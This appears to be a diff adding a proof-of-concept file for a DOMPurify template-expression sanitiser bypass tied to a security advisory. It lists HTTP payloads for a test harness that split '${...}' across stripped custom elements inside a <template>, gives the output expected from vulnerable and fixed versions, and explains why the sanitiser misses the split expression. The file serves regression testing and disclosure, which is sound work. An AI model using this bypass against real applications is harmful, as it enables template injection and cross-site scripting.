@@ -1,0 +1,35 @@
+GHSA-gvmj-g25r-r7wr / CVE-2026-65900 - DOMPurify SAFE_FOR_TEMPLATES <template> bypass
+Payloads and expected harness output (harness = harness/server.js)
+
+1) RETURN_DOM (string input) and RETURN_DOM_FRAGMENT
+   POST /sanitize[?mode=return_dom_fragment]
+   Content-Type: text/plain
+
+   <p>x</p><template><x-a>$</x-a><x-b>{DOMPURIFY_TEMPLATE_BYPASS_7f3a}</x-b></template>
+
+   The leading <p>x</p> matters: DOMParser puts a leading <template> into <head>,
+   which DOMPurify does not return/sanitize for RETURN_DOM. Any body-level element
+   before the template fixes that.
+
+   Vulnerable (3.4.4 - 3.4.7): template_text = "${DOMPURIFY_TEMPLATE_BYPASS_7f3a}"
+   Fixed (3.4.8+):             template_text = " "
+
+2) IN_PLACE (DOM node input)
+   POST /sanitize?mode=in_place
+   Content-Type: text/plain
+
+   <template><x-a>$</x-a><x-b>{DOMPURIFY_TEMPLATE_BYPASS_7f3a}</x-b></template>
+
+   Vulnerable (3.4.3 - 3.4.7): template_text = "${DOMPURIFY_TEMPLATE_BYPASS_7f3a}"
+   Fixed (3.4.8+):             template_text = " "
+
+Notes:
+- Custom elements <x-a>/<x-b> are removed by DOMPurify (not in default ALLOWED_TAGS),
+  but KEEP_CONTENT defaults to true, so their text children are moved into the
+  <template>.content fragment as two adjacent text nodes: "$" and "{...}".
+- Neither fragment matches TMPLIT_EXPR (/\${[\w\W]*/g), MUSTACHE_EXPR or ERB_EXPR,
+  so per-node scrubbing leaves them alone.
+- The harness then calls template.content.normalize() (the step template engines
+  perform) and reads textContent, which reassembles "${...}".
+- A fixed DOMPurify recurses into template.content in _scrubTemplateExpressions,
+  normalizes the two text nodes into one, and replaces the expression with " ".
